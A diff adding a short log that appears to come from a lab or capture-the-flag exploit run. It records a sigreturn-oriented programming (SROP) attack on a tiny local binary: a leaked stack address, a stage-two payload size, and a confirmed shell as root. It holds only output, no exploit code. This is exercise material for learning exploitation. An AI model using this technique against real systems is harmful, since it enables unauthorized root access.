@@ -1,0 +1,8 @@
+[*] start / syscall;ret : 0x4000b0 / 0x4000be
+[x] Starting local process '/workspace/08_advanced_srop/smallest'
+[+] Starting local process '/workspace/08_advanced_srop/smallest': pid 8
+[+] leaked envp[0] = 0x7ffd09fccf2a -> using stack area 0x7ffd09fccd2a
+[*] stage 2: 344 bytes, frame=304, string @ 0x7ffd09fcce6a
+[+] [srop] shell confirmed: PWNED::srop
+    uid=0(root) gid=0(root) groups=0(root)
+[*] Stopped process '/workspace/08_advanced_srop/smallest' (pid 8)
